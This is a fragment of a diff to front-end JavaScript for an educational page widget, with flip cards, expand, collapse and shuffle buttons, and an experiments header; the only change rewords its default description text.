+    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' opened';} }
     f.addEventListener('click',tog); f.addEventListener('keydown',function(e){ if(e.key==='Enter'||e.key===' '){e.preventDefault();tog();} }); g.appendChild(f); });
   var row=el('div','row'); row.style.marginTop='14px'; var a=el('button','btn sm','Expand all'), b=el('button','btn sm','Collapse all'), s=el('button','btn sm','↻ Shuffle'); a.type=b.type=s.type='button';
   a.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.add('on');});}; b.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.remove('on');});}; s.onclick=function(){shuffle($$('.flip',g)).forEach(function(f){g.appendChild(f);});};
@@ -1578,7 +1578,7 @@ Array.prototype.forEach.call(blocks,function(w,wi){
   head.innerHTML='<span class="w-badge">Experiments</span><span class="w-title">'+esc(w.dataset.title||'Try it and explain')+'</span><span class="w-score"></span>';
   w.insertBefore(head,w.firstChild);
   var desc=document.createElement('p'); desc.className='w-desc';
-  desc.innerHTML=w.dataset.desc||'Run each experiment in the program: first <b>predict</b> the result, then <b>observe</b>, then open the <b>explanation</b> and write your own conclusion. All your marks are saved in this browser.';
+  desc.innerHTML=w.dataset.desc||'Carry out each experiment in the program: first <b>predict</b> the result, then <b>observe</b>, then open the <b>explanation</b> and write your own conclusion. All marks are saved in this browser.';
   head.insertAdjacentElement('afterend',desc);
   var sum=document.createElement('div'); sum.className='tr-sum'; sum.innerHTML='<span class="v"></span><div class="bar"><i></i></div><button class="btn sm" type="button">Expand all</button>'; w.appendChild(sum);
   var list=document.createElement('div'); list.className='trials'; w.appendChild(list);
